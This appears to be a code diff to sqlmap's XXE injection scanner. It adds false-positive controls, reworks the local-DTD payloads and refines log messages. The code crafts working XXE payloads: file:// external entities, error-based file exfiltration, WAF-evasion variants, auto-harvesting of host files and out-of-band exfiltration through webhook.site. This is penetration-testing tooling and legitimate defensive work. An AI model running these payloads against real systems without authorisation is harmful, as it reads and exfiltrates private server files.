@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -9,11 +9,9 @@ import re
 import time
 
 from lib.core.common import beep
-from lib.core.common import dataToOutFile
 from lib.core.common import randomStr
 from lib.core.common import readInput
 from lib.core.common import singleTimeWarnMessage
-from lib.core.convert import getBytes
 from lib.core.convert import getText
 from lib.core.convert import getUnicode
 from lib.core.convert import htmlUnescape
@@ -24,6 +22,7 @@ from lib.core.dicts import POST_HINT_CONTENT_TYPES
 from lib.core.enums import CUSTOM_LOGGING
 from lib.core.enums import HTTP_HEADER
 from lib.core.enums import HTTPMETHOD
+from lib.core.enums import PLACE
 from lib.core.settings import ASTERISK_MARKER
 from lib.core.settings import XXE_BLACKHOLE_HOST
 from lib.core.settings import XXE_ERROR_SIGNATURES
@@ -40,6 +39,10 @@ from lib.core.settings import XXE_TIME_THRESHOLD
 from lib.core.settings import UPPER_RATIO_BOUND
 from lib.request.connect import Connect as Request
 from lib.utils.nonsql import ratio as _ratio
+from lib.utils.nonsql import reportFile
+from lib.utils.nonsql import saveFile
+from lib.utils.nonsql import storeAbility
+from lib.utils.nonsql import storeFinding
 from lib.utils.xrange import xrange
 from thirdparty.six.moves import urllib as _urllib
 
@@ -104,6 +107,10 @@ def _cleanBody():
     _MARKER = None
     data = getText(conf.data or "")
     mark = kb.customInjectionMark or "\x00"
+    if kb.get("processUserMarks") and mark not in data:
+        # target processing strips the marker from conf.data after recording the pre-strip body in
+        # conf.parameters[CUSTOM_POST]; recover it so an explicit marker is still honoured
+        data = getText(conf.parameters.get(PLACE.CUSTOM_POST) or "") or data
     if kb.get("processUserMarks") and mark in data:
         # user chose the injection point explicitly - honour it as the SOLE spot
         _MARKER = "xxemark%s" % randomStr(10, lowercase=True)
@@ -133,9 +140,6 @@ def _auxHeaders():
 def _send(body):
     """Issue one request with a fully-crafted XML body, preserving sqlmap's normal
     request machinery (URL, cookies, headers, proxy, delay) for everything else."""
-
-    if conf.delay:
-        time.sleep(conf.delay)
 
     if _MARKER and not isinstance(body, bytes) and _MARKER in body:
         body = body.replace(_MARKER, "")   # strip any unreplaced placeholder before sending
@@ -335,31 +339,27 @@ def _echoed(page):
     return False
 
 
+def _unreferenced(payload, reference, encoding=None):
+    """Negative control: True if SENTINEL comes back also for the same payload having the entity declared but
+    never referenced. Parser has nothing to expand/fetch then, so that response only repeats (parts of) the
+    request (e.g. echo with special characters stripped, or a refusal such as defusedxml's
+    "EntitiesForbidden(name='xxe', system_id='file:///...')")"""
+
+    body = payload.replace(reference, "")
+    return SENTINEL in getUnicode(_send(getText(body).encode(encoding) if encoding else body))
+
+
 def _report(title, payload, vulnType="XXE injection"):
+    if _MARKER:
+        payload = payload.replace(_MARKER, "")   # as in _send()
+
     if conf.beep:
         beep()
     place = conf.method or HTTPMETHOD.POST
     conf.dumper.singleString("---\nParameter: XML body (%s)\n    Type: %s\n    Title: %s\n    Payload: %s\n---" % (place, vulnType, title, payload))
-
-
-def _saveFileRead(remoteFile, content):
-    """Save an XXE-read file to the output directory (parity with '--file-read') and
-    return its local path, or None if it could not be written."""
-    try:
-        return dataToOutFile(remoteFile, getBytes(content))
-    except Exception as ex:
-        logger.debug("could not save XXE-read file to disk: %s" % getUnicode(ex))
-        return None
-
-
-def _dumpFileRead(remoteFile, content):
-    """Save a single XXE-read file and list it; fall back to a console dump if the
-    file cannot be written."""
-    localPath = _saveFileRead(remoteFile, content)
-    if localPath:
-        conf.dumper.rFile([localPath])
-    else:
-        conf.dumper.singleString("XXE file read ('%s'):\n%s" % (remoteFile, content))
+    storeFinding("XML body", None, vulnType, title, payload)
+    if vulnType == "XXE injection":
+        storeAbility("file")
 
 
 def _harvestFiles(xml, rootName):
@@ -467,7 +467,7 @@ def _tryInternal(xml, rootName, baseline, index=None):
     payload = _placeRef(_buildDoctype(xml, rootName, subset), "&%s;" % ent, attrs=True, index=index)
     page = _send(payload)
 
-    if SENTINEL in page and ("&%s;" % ent) not in page and not _echoed(page) and SENTINEL not in baseline:
+    if SENTINEL in page and ("&%s;" % ent) not in page and not _echoed(page) and SENTINEL not in baseline and not _unreferenced(payload, "&%s;" % ent):
         return payload, page
     return None, page
 
@@ -564,7 +564,7 @@ def _tryInbandFileRead(xml, rootName, fileName):
         if control is not None and _ratio(control, data) >= UPPER_RATIO_BOUND:
             # a nonexistent path returned the same/similar text -> a path-independent placeholder, not
             # the requested file's contents
-            logger.debug("XXE raw read of '%s' matches a nonexistent-path control; rejecting placeholder" % fileName)
+            logger.debug("XXE read of '%s' returns the same content as a nonexistent file, ignoring it" % fileName)
             return None, None
         return data, payload
 
@@ -617,9 +617,29 @@ def _tryError(xml, rootName):
     subset = '<!ENTITY %% xxe SYSTEM "file:///%s/nonexistent">\n%%xxe;' % SENTINEL
     payload = _buildDoctype(xml, rootName, subset)
     page = _send(payload)
-    if SENTINEL in page and not _echoed(page):
+    if SENTINEL in page and not _echoed(page) and not _unreferenced(payload, "%xxe;"):
         return payload, page
     return None, page
+
+
+def _localDtdPayloads(xml, rootName, dtdPath, entName, content):
+    """Payloads which redefine the parameter entity of an on-disk DTD, as tuples with the part that loads it (used for
+    the negative control). libxml refuses the content being referenced from inside of the document (i.e. "PEReferences
+    forbidden in internal subset"), hence the second one, where the very same DTD is the external one"""
+
+    # Note: that one is being used inside of a declaration (i.e. <!ELEMENT name (%constant;)>), hence it has to be closed first
+    if entName == "constant":
+        content = "aaa)>%s<!ELEMENT aa (bb" % content
+
+    entity = "<!ENTITY %% %s '%s'>" % (entName, content)
+    yield _buildDoctype(xml, rootName, '<!ENTITY %% local_dtd SYSTEM "%s">\n%s\n%%local_dtd;' % (dtdPath, entity)), "%local_dtd;"
+
+    doctype = _scanDoctype(xml)
+    if not doctype or doctype["subsetOpen"] is None:
+        reference = ' SYSTEM "%s"' % dtdPath
+        if doctype:
+            xml = xml[:doctype["start"]] + xml[doctype["end"]:]
+        yield _buildDoctype(xml, rootName, entity).replace("<!DOCTYPE %s" % rootName, "<!DOCTYPE %s%s" % (rootName, reference), 1), reference
 
 
 def _tryLocalDtd(xml, rootName):
@@ -628,15 +648,11 @@ def _tryLocalDtd(xml, rootName):
     the resulting parser error - no outbound network required."""
 
     for dtdPath, entName in XXE_LOCAL_DTDS:
-        subset = (
-            '<!ENTITY %% local_dtd SYSTEM "%s">\n'
-            "<!ENTITY %% %s '<!ENTITY &#x25; xxe SYSTEM \"file:///%s/nonexistent\">&#x25;xxe;'>\n"
-            "%%local_dtd;"
-        ) % (dtdPath, entName, SENTINEL)
-        payload = _buildDoctype(xml, rootName, subset)
-        page = _send(payload)
-        if SENTINEL in page and not _echoed(page):
-            return payload, page
+        content = '<!ENTITY &#x25; xxe SYSTEM "file:///%s/nonexistent">&#x25;xxe;' % SENTINEL
+        for payload, reference in _localDtdPayloads(xml, rootName, dtdPath, entName, content):
+            page = _send(payload)
+            if SENTINEL in page and not _echoed(page) and not _unreferenced(payload, reference):
+                return payload, page
     return None, ""
 
 
@@ -660,6 +676,8 @@ def _tryErrorExfil(xml, rootName, errorChannel=False):
              (_toSystemId(fileName), False))
 
     def _extract(page, isB64):
+        if not page or _echoed(page):
+            return None
         pattern = (r"file:/+%s/([A-Za-z0-9+/=]+)" if isB64 else r"file:/+%s/([^\s'\"<>;)]+)") % re.escape(marker)
         match = re.search(pattern, getUnicode(page))
         if not match:
@@ -669,7 +687,13 @@ def _tryErrorExfil(xml, rootName, errorChannel=False):
                 return getText(decodeBase64(match.group(1))) or None
             except Exception:
                 return None
-        return match.group(1)
+        content = match.group(1)
+        # An error page that merely echoes the requested systemId (e.g. a parser refusing to resolve the
+        # external entity) contains the unexpanded '%file;' placeholder escaped as '&#x25;file;' - never
+        # file content. Reject it instead of presenting the payload fragment as the read file.
+        if "%file" in content or "&#x25;" in content or "&#37;" in content:
+            return None
+        return content
 
     # (a) local-DTD repurposing - no egress
     for dtdPath, entName in XXE_LOCAL_DTDS:
@@ -677,10 +701,11 @@ def _tryErrorExfil(xml, rootName, errorChannel=False):
             inner = ('<!ENTITY &#x25; file SYSTEM "%s">'
                      '<!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///%s/&#x25;file;&#x27;>">'
                      '&#x25;eval;&#x25;error;') % (systemId, marker)
-            subset = '<!ENTITY %% local_dtd SYSTEM "%s">\n<!ENTITY %% %s \'%s\'>\n%%local_dtd;' % (dtdPath, entName, inner)
-            content = _extract(_send(_buildDoctype(xml, rootName, subset)), isB64)
-            if content:
-                return content, fileName
+            for payload, reference in _localDtdPayloads(xml, rootName, dtdPath, entName, inner):
+                content = _extract(_send(payload), isB64)
+                # Note: without the reference nothing is being read (i.e. page just repeats parts of the request)
+                if content and marker not in getUnicode(_send(payload.replace(reference, ""))):
+                    return content, fileName
 
     # (b) DTD we host on the exfil service - egress + verbose errors (third party):
     # skip on a blind target (no error channel) and without explicit OOB consent
@@ -728,7 +753,7 @@ def _tryEvasions(xml, rootName, baseline):
     subset = '<!ENTITY %s "%s">' % (ent, SENTINEL)
     body = _placeRef(_buildDoctype(xml, rootName, subset), "&%s;" % ent)
     page = _send(getText(body).encode("utf-16"))   # BOM-prefixed UTF-16, py2/py3 alike
-    if SENTINEL in page and not _echoed(page) and SENTINEL not in baseline:
+    if SENTINEL in page and not _echoed(page) and SENTINEL not in baseline and not _unreferenced(body, "&%s;" % ent, "utf-16"):
         return "In-band via UTF-16 re-encoding (WAF evasion)", getUnicode(body)
 
     # (2) PUBLIC keyword instead of SYSTEM: bypasses filters that only blocklist
@@ -736,7 +761,7 @@ def _tryEvasions(xml, rootName, baseline):
     subset = '<!ENTITY %% xxe PUBLIC "-//sqlmap//XXE//EN" "file:///%s/nonexistent">\n%%xxe;' % SENTINEL
     body = _buildDoctype(xml, rootName, subset)
     page = _send(body)
-    if SENTINEL in page and not _echoed(page):
+    if SENTINEL in page and not _echoed(page) and not _unreferenced(body, "%xxe;"):
         return "Error-based via PUBLIC keyword (WAF evasion)", body
 
     return None, None
@@ -759,7 +784,9 @@ def _tryTimeBlind(xml, rootName):
     entity aimed at a non-routable TEST-NET host stalls a fetching parser on the
     connection. Confirmed only on a large, reproducible delay measured against a
     DTD-processing control (an internal parameter entity, no fetch) - so DTD
-    overhead alone cannot trip it and only the outbound-fetch stall counts."""
+    overhead alone cannot trip it and only the outbound-fetch stall counts. The same
+    entity aimed at a closed local port (refused at once) must be fast, otherwise it
+    is something stalling on the payload itself (e.g. WAF tarpit)."""
 
     control = _buildDoctype(xml, rootName, '<!ENTITY %% c "x">\n%%c;')
     baseline = max(_timed(control, conf.timeout), _timed(control, conf.timeout))
@@ -776,6 +803,8 @@ def _tryTimeBlind(xml, rootName):
         payload = _buildDoctype(xml, rootName, subset)
 
         if _timed(payload, probeTimeout) < threshold:
+            return None
+        if _timed(payload.replace(XXE_BLACKHOLE_HOST, "127.0.0.1:1"), probeTimeout) >= threshold:
             return None
         if _timed(payload, probeTimeout) < threshold:   # must reproduce
             return None
@@ -823,15 +852,15 @@ def _tryOobExfil(xml, rootName):
 
     # Note: provided (own) OOB server is not a consent for contacting a public service (needed for hosting of the external DTD)
     if conf.get("oobServer"):
-        message = "file exfiltration requires hosting of an external DTD, which provided OOB server can't do. "
-        message += "Do you want to use public service (webhook.site) for that? [y/N] "
+        message = "file exfiltration requires hosting an external DTD, which is not supported by the provided out-of-band server. "
+        message += "Do you want to use a public service (webhook.site) for that? [y/N] "
         if not readInput(message, default='N', boolean=True):
             return None
 
     wh = WebhookSite()
     exfilToken = wh.newToken()
     if not exfilToken:
-        logger.debug("out-of-band exfiltration tier skipped (could not reach the exfil service)")
+        logger.debug("skipping out-of-band exfiltration (could not reach the exfiltration service)")
         return None
 
     marker = randomStr(10, lowercase=True)
@@ -882,15 +911,15 @@ def _tryOob(xml, rootName):
     from lib.request.interactsh import Interactsh, hasCrypto
 
     if not hasCrypto():
-        logger.debug("out-of-band blind XXE tier skipped (optional 'pycryptodome' not installed)")
+        logger.debug("skipping out-of-band blind XXE test (optional library 'pycryptodome' is not installed)")
         return None
 
     client = Interactsh(server=conf.get("oobServer"))
     if not client.registered:
-        logger.debug("out-of-band blind XXE tier skipped (could not register with an interaction server)")
+        logger.debug("skipping out-of-band blind XXE test (could not register with an interaction server)")
         return None
 
-    singleTimeWarnMessage("using out-of-band interaction server '%s' for blind XXE confirmation (override with '--oob-server')" % client.server)
+    singleTimeWarnMessage("using out-of-band interaction server '%s' for blind XXE confirmation (override with option '--oob-server')" % client.server)
     try:
         url = client.url()
         subset = '<!ENTITY %% oob SYSTEM "%s">\n%%oob;' % url
@@ -913,7 +942,7 @@ def xxeScan():
 
     debugMsg = "'--xxe' is self-contained: it detects XML External Entity injection "
     debugMsg += "in the request body and, once confirmed, automatically harvests high-value "
-    debugMsg += "host files (or reads '--file-read' when given). SQL enumeration switches "
+    debugMsg += "host files (or the file given with option '--file-read'). SQL enumeration switches "
     debugMsg += "(--banner, --dbs, --tables, --dump) are ignored"
     logger.debug(debugMsg)
 
@@ -949,15 +978,15 @@ def xxeScan():
             break
     if payload:
         expansionSeen = True
-        logger.info("the XML body processes DTD/internal entities (in-band reflection confirmed)")
+        logger.info("the XML parser processes DTD/internal entities (in-band reflection confirmed)")
 
         if conf.get("fileRead"):
             content, readPayload = _tryInbandFileRead(xml, rootName, conf.fileRead)
             if content:
                 found = True
-                logger.info("in-band XXE file-read impact confirmed for '%s'" % conf.fileRead)
+                logger.info("in-band XXE file read of '%s' succeeded" % conf.fileRead)
                 _report("In-band file read ('%s')" % conf.fileRead, readPayload)
-                _dumpFileRead(conf.fileRead, content)
+                reportFile("XXE", conf.fileRead, content)
         else:
             # No targeted '--file-read': AUTO-HARVEST a curated set of high-value files (the data
             # stays in the response, no third party). `--xxe` is an auxiliary, self-contained switch
@@ -969,12 +998,12 @@ def xxeScan():
                 found = True
                 firstPath, _, firstPayload = harvested[0]
                 harvested += _harvestSource(xml, rootName, harvested)   # server-side app source (php://filter)
-                logger.info("in-band XXE file-read impact confirmed; harvested %d file(s)" % len(harvested))
+                logger.info("in-band XXE file read confirmed (%d file(s) harvested)" % len(harvested))
                 _report("In-band file read (auto-harvest, e.g. '%s')" % firstPath, firstPayload)
                 saved = []
                 for path, content, _ in harvested:
                     logger.info("read remote file '%s' (%d bytes)" % (path, len(content)))
-                    localPath = _saveFileRead(path, content)
+                    localPath = saveFile(path, content)
                     if localPath:
                         saved.append(localPath)
                     else:
@@ -990,15 +1019,15 @@ def xxeScan():
                     systemId = "php://filter" if readPayload else None
                 if systemId:
                     found = True
-                    logger.info("in-band XXE file-read impact confirmed (external entity, e.g. '%s')" % systemId)
-                    _report("In-band file-read impact (external entity '%s')" % systemId, readPayload)
+                    logger.info("in-band XXE file read confirmed (external entity, e.g. '%s')" % systemId)
+                    _report("In-band file read (external entity '%s')" % systemId, readPayload)
 
         if not found:
             # Only INTERNAL general-entity expansion is reachable - external retrieval / local file
             # access / XInclude / OOB were NOT proven. That is a parser-configuration weakness, NOT a
             # confirmed XXE (which requires external resolution). Report it as its own, weaker finding
             # so it is not conflated with a true external-entity XXE.
-            _report("DTD/internal general entity expansion enabled (external entity access NOT confirmed)",
+            _report("DTD/internal general entity expansion enabled (external entity access not confirmed)",
                     payload, vulnType="XML parser configuration")
 
     # T3: error-based (works where entities are not reflected but errors leak). A
@@ -1019,7 +1048,7 @@ def xxeScan():
         if payload:
             found = errorChannel = True
             backend = _fingerprint(page) or "Generic XML"
-            logger.info("the XML body is vulnerable to XXE injection (error-based via local-DTD repurposing, no egress required)")
+            logger.info("the XML body is vulnerable to XXE injection (error-based through a repurposed local DTD, no outbound connection required)")
             _report("Error-based (local-DTD repurposing, back-end: '%s')" % backend, payload)
 
     # T3c: error-based FILE EXFILTRATION - only on an explicit '--file-read' request.
@@ -1031,7 +1060,7 @@ def xxeScan():
             found = True
             logger.info("error-based in-band XXE file read of '%s' succeeded" % fileName)
             _report("Error-based in-band file read ('%s')" % fileName, "<error-based exfiltration of '%s'>" % fileName)
-            _dumpFileRead(fileName, content)
+            reportFile("XXE", fileName, content)
 
     # T4: XInclude fallback (no DOCTYPE/entity control needed). Reflection never latched a location
     # here, so sweep the leaf text nodes (a schema-rejected or non-parsed first leaf otherwise hides it).
@@ -1058,11 +1087,11 @@ def xxeScan():
     # Skipped once in-band reflection worked: the target is demonstrably not blind, so the (slow)
     # blind tiers add nothing and would needlessly stall.
     if not found and not expansionSeen:
-        logger.debug("attempting time-based blind XXE (external entity to a non-routable host); this can be slow")
+        logger.debug("attempting time-based blind XXE (external entity to a non-routable host), which might take a while")
         payload = _tryTimeBlind(xml, rootName)
         if payload:
             found = True
-            logger.info("the XML body is vulnerable to XXE injection (time-based blind, external entity resolution reaches out-of-band)")
+            logger.info("the XML body is vulnerable to XXE injection (time-based blind, parser tries to resolve external entities)")
             _report("Time-based blind (external entity to non-routable host)", payload)
 
     # T7: out-of-band tiers - THIRD PARTY, so only on explicit consent (default NO). Also blind-only
@@ -1077,9 +1106,9 @@ def xxeScan():
                 if exfil["content"]:
                     logger.info("blind XXE out-of-band file read of '%s' succeeded" % exfil["filename"])
                     _report("Out-of-band blind file read ('%s')" % exfil["filename"], exfil["payload"])
-                    _dumpFileRead(exfil["filename"], exfil["content"])
+                    reportFile("XXE", exfil["filename"], exfil["content"])
                 else:
-                    logger.info("blind XXE confirmed (out-of-band; target fetched the hosted DTD)")
+                    logger.info("blind XXE confirmed (out-of-band, target fetched the hosted DTD)")
                     _report("Out-of-band blind (hosted-DTD callback)", exfil["payload"])
         else:
             result = _tryOob(xml, rootName)
@@ -1093,7 +1122,7 @@ def xxeScan():
         if expansionSeen:
             # in-band entity processing is real, but no external-entity/blind oracle was reachable
             # (typically external entities disabled) - report honestly rather than overstate impact
-            logger.info("DTD/internal entity processing is enabled, but no external-entity file-read or blind XXE oracle was established")
+            logger.info("DTD/internal entity processing is enabled, but neither external entity file read nor blind XXE could be confirmed")
             logger.info("XXE scan complete")
             return
         # Reachable-but-not-exploitable diagnostics: distinguish a hardened parser
@@ -1104,7 +1133,7 @@ def xxeScan():
         else:
             backend = _fingerprint(probe)
             if backend:
-                logger.info("the XML body reaches a parser (back-end: '%s') but no XXE oracle could be established" % backend)
+                logger.info("the XML body reaches a parser (back-end: '%s'), but XXE could not be confirmed" % backend)
             logger.warning("the XML body does not appear to be injectable via XXE")
         return
 
